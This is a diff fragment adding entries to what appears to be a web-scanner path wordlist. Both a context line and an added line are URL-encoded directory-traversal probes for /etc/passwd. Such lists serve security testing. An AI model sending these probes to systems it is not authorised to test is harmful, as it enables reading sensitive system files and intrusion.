@@ -76,3 +76,5 @@
 /allversions
 /admin/public/index.html
 /public/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e/etc/passwd
+/{{rand_text_alpha(10)}}
+/static/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
